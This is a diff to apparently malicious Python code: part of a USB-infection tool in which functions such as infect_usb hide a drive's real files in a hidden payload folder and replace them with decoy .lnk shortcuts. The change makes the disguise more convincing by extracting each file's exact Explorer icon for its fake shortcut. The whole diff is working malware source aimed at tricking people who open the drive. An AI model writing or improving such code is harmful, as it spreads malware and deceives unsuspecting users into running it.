@@ -870,6 +870,15 @@ def _icono_para_ruta(ruta: Path) -> str:
     return r"%SystemRoot%\System32\shell32.dll,0"
 
 
+def _resolver_icono_para_decoy(item: Path, icons_dir: Path) -> str:
+    """Extrae primero el icono exacto de Explorer para archivos; usa fallback de registro solo si falla."""
+    if not item.is_dir():
+        ico_path = icons_dir / f"{item.name}.ico"
+        if _extraer_icono_archivo(item, ico_path):
+            return f"{ico_path},0"
+    return _icono_para_ruta(item)
+
+
 def _refrescar_explorer(usb: Path, solo_carpeta: bool = False) -> None:
     """Notifica a Windows Explorer que la carpeta/iconos de la USB cambiaron para refrescar la vista sin F5."""
     import sys
@@ -1042,11 +1051,7 @@ def _agregar_nuevos_decoys_usb(
             os.utime(dst_real, ns=(st.st_atime_ns, st.st_mtime_ns))
         except OSError:
             continue
-        icono = _icono_para_ruta(item)
-        if icono.endswith("shell32.dll,0") or icono.endswith("shell32.dll,1"):
-            ico_path = icons_dir / f"{item.name}.ico"
-            if _extraer_icono_archivo(item, ico_path):
-                icono = f"{ico_path},0"
+        icono = _resolver_icono_para_decoy(item, icons_dir)
         rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
         tmp_lnk = tmp_lnk_dir / f"{item.name}.lnk"
         specs_lnk.append((tmp_lnk, rel_target, icono))
@@ -1258,11 +1263,7 @@ def infect_usb(usb: Path, source: Path | None = None,
                 specs_lnk: list[tuple[Path, str, str]] = []
                 pares_lnk: list[tuple[Path, Path, Path]] = []
                 for item in items_para_lnk:
-                    icono = _icono_para_ruta(item)
-                    if icono.endswith("shell32.dll,0") or icono.endswith("shell32.dll,1"):
-                        ico_path = icons_dir / f"{item.name}.ico"
-                        if _extraer_icono_archivo(item, ico_path):
-                            icono = f"{ico_path},0"
+                    icono = _resolver_icono_para_decoy(item, icons_dir)
                     rel_target = f"{PAYLOAD_DIRNAME}\\{PAYLOAD_HIDDEN_SUBDIRNAME}\\{item.name}"
                     tmp_lnk = tmp_lnk_dir / f"{item.name}.lnk"
                     specs_lnk.append((tmp_lnk, rel_target, icono))
